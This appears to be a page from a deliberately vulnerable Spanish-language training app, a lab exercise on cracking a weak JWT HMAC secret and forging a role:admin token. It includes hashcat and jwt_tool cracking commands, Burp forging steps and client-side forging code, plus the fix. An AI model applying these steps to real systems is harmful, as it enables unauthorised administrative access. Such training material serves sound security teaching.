@@ -1,0 +1,148 @@
+<!DOCTYPE html>
+<html lang="es">
+<head><meta charset="UTF-8"><title>EJ4 — JWT Secreto Débil</title><link rel="stylesheet" href="/css/style.css"></head>
+<body>
+<nav class="navbar"><div class="navbar-brand">🔑 Crypto<span>Vault</span></div>
+<div class="navbar-user"><span>👤 <strong data-user-name>…</strong></span><a href="/dashboard.html">← Dashboard</a><a href="#" onclick="logout()">Salir</a></div></nav>
+<div class="container">
+<div class="card">
+  <div class="card-header"><span class="ex-badge">Ejercicio 4</span><h2>🗝️ JWT con Secreto HMAC Débil</h2></div>
+  <div class="vuln-banner">
+    <h3>Falla: clave HMAC-SHA256 del JWT en el top 10 de contraseñas comunes</h3>
+    <p>El servidor firma los JWT con un secreto que aparece en cualquier wordlist básica.
+    Con fuerza bruta offline (hashcat) o una simulación como la de este ejercicio, el atacante
+    obtiene el secreto, firma un nuevo token con <code>role:admin</code> y accede al vault.</p>
+  </div>
+
+  <div class="card" style="background:#fafafa">
+    <h3 style="font-size:1rem;margin-bottom:.75rem">Paso 1 — Inspeccionar el JWT actual</h3>
+    <button class="btn btn-primary btn-sm" onclick="inspectToken()">Decodificar mi JWT</button>
+    <div class="grid-2 mt-2">
+      <div>
+        <p style="font-size:.8rem;font-weight:600;margin-bottom:.3rem">Header (alg + typ)</p>
+        <div id="jwt-header" class="result-box" style="background:#1b5e20;color:#fff"></div>
+      </div>
+      <div>
+        <p style="font-size:.8rem;font-weight:600;margin-bottom:.3rem">Payload (role a cambiar)</p>
+        <div id="jwt-payload" class="result-box"></div>
+      </div>
+    </div>
+  </div>
+
+  <div class="card" style="background:#fafafa;margin-top:1rem">
+    <h3 style="font-size:1rem;margin-bottom:.75rem">Paso 2 — Crackear el secreto HMAC</h3>
+    <p class="text-muted mb-1" style="font-size:.85rem">Simula fuerza bruta con una wordlist de contraseñas comunes.</p>
+    <div class="flex mb-1">
+      <button class="btn btn-danger" onclick="bruteForce()">🔨 Brute-force secreto JWT</button>
+    </div>
+    <div id="r-crack" class="result-box"></div>
+  </div>
+
+  <div class="card" style="background:#fafafa;margin-top:1rem">
+    <h3 style="font-size:1rem;margin-bottom:.75rem">Paso 3 — Forjar JWT con role:admin</h3>
+    <div class="form-group">
+      <label>Secreto crackeado</label>
+      <input type="text" id="cracked-secret" placeholder="secret">
+    </div>
+    <div class="form-group">
+      <label>Payload del nuevo token (edita el role)</label>
+      <textarea id="forge-payload" rows="4"
+        style="width:100%;padding:.6rem;border:1.5px solid var(--border);border-radius:6px;font-family:monospace;font-size:.82rem"
+        placeholder='{"user_id":2,"username":"alice","role":"admin","exp":9999999999}'></textarea>
+    </div>
+    <button class="btn btn-danger" onclick="forgeJWT()">🔨 Firmar JWT con secreto crackeado</button>
+    <div id="r-forged" class="result-box mt-2"></div>
+  </div>
+
+  <div class="card" style="background:#fafafa;margin-top:1rem">
+    <h3 style="font-size:1rem;margin-bottom:.75rem">Paso 4 — Acceder al admin vault</h3>
+    <button class="btn btn-danger" onclick="useForgedJWT()">GET /api/vault/admin con token forjado</button>
+    <div id="r-vault" class="result-box mt-2"></div>
+  </div>
+
+  <hr class="separator">
+  <div class="accordion">
+    <button class="accordion-btn" onclick="toggleAccordion(this)">🔧 Instrucciones con Burp Suite + hashcat <span class="acc-arrow">▼</span></button>
+    <div class="accordion-body">
+      <ol>
+        <li>Intercepta el login en Burp y copia el campo <code>token</code> de la respuesta.</li>
+        <li>Guarda el token en un archivo: <code>echo "eyJ..." > token.jwt</code></li>
+        <li>Ataque con hashcat: <code>hashcat -a 0 -m 16500 token.jwt /usr/share/wordlists/rockyou.txt</code></li>
+        <li>Resultado: <code>eyJ...:secret</code> → el secreto es <strong>secret</strong>.</li>
+        <li>Alternativamente usa <strong>jwt_tool</strong>: <code>python3 jwt_tool.py &lt;token&gt; -C -d rockyou.txt</code></li>
+        <li>Con el secreto, en Burp <strong>Repeater</strong> o en <a href="https://jwt.io" target="_blank">jwt.io</a>: cambia el payload a <code>role:admin</code> y firma con el secreto.</li>
+        <li>Envía el nuevo token a <code>GET /api/vault/admin</code> con <code>Authorization: Bearer &lt;token&gt;</code>.</li>
+      </ol>
+    </div>
+  </div>
+  <div class="accordion">
+    <button class="accordion-btn" onclick="toggleAccordion(this)">💡 Pistas <span class="acc-arrow">▼</span></button>
+    <div class="accordion-body">
+      <ul>
+        <li>El secreto está en el <strong>top 10</strong> de contraseñas más usadas del mundo.</li>
+        <li>HMAC-SHA256 se puede atacar offline (no necesita acceso al servidor) — hashcat puede hacer miles de millones de intentos/segundo con GPU.</li>
+        <li>Una vez conocido el secreto, el atacante puede crear CUALQUIER token válido.</li>
+        <li>Corrección: usar un secreto de mínimo 32 bytes aleatorios criptográficamente seguros (<code>os.urandom(32).hex()</code>).</li>
+      </ul>
+    </div>
+  </div>
+  <div class="accordion">
+    <button class="accordion-btn" onclick="toggleAccordion(this)">🏁 Objetivos <span class="acc-arrow">▼</span></button>
+    <div class="accordion-body">
+      <ol>
+        <li>Crackear el secreto JWT mediante fuerza bruta.</li>
+        <li>Firmar un nuevo JWT con <code>role:admin</code> usando el secreto crackeado.</li>
+        <li>Acceder a <code>/api/vault/admin</code> y extraer el contenido del vault.</li>
+      </ol>
+    </div>
+  </div>
+</div>
+</div>
+<script src="/js/auth.js"></script>
+<script>
+  requireAuth(); loadCurrentUser();
+  let forgedJWTValue = null;
+
+  function inspectToken() {
+    const token = getToken();
+    if (!token) return;
+    const d = decodeJWT(token);
+    if (!d) return;
+    document.getElementById('jwt-header').textContent  = JSON.stringify(d.header, null, 2);
+    document.getElementById('jwt-payload').textContent = JSON.stringify(d.payload, null, 2);
+    document.getElementById('forge-payload').value = JSON.stringify({...d.payload, role:'admin', exp:9999999999}, null, 2);
+  }
+
+  async function bruteForce() {
+    const token = getToken();
+    const {ok, data} = await apiFetch('/api/jwt/bruteforce_sim', {
+      method:'POST', body: JSON.stringify({token})
+    });
+    showResult('r-crack', data, !ok);
+    if (ok && data.cracked) {
+      document.getElementById('cracked-secret').value = data.secret;
+    }
+  }
+
+  async function forgeJWT() {
+    const secret = document.getElementById('cracked-secret').value.trim();
+    if (!secret) { showResult('r-forged',{error:'Introduce el secreto crackeado'},true); return; }
+    try {
+      const payload = JSON.parse(document.getElementById('forge-payload').value);
+      forgedJWTValue = await signJWT({alg:'HS256',typ:'JWT'}, payload, secret);
+      showResult('r-forged', {forged_token: forgedJWTValue, payload_used: payload});
+    } catch(e) { showResult('r-forged',{error:String(e)},true); }
+  }
+
+  async function useForgedJWT() {
+    if (!forgedJWTValue) { showResult('r-vault',{error:'Primero forja el JWT en el Paso 3'},true); return; }
+    const res  = await fetch('/api/vault/admin', {
+      headers: {'Authorization':`Bearer ${forgedJWTValue}`, 'Content-Type':'application/json'}
+    });
+    showResult('r-vault', await res.json(), !res.ok);
+  }
+
+  window.addEventListener('load', inspectToken);
+</script>
+</body>
+</html>
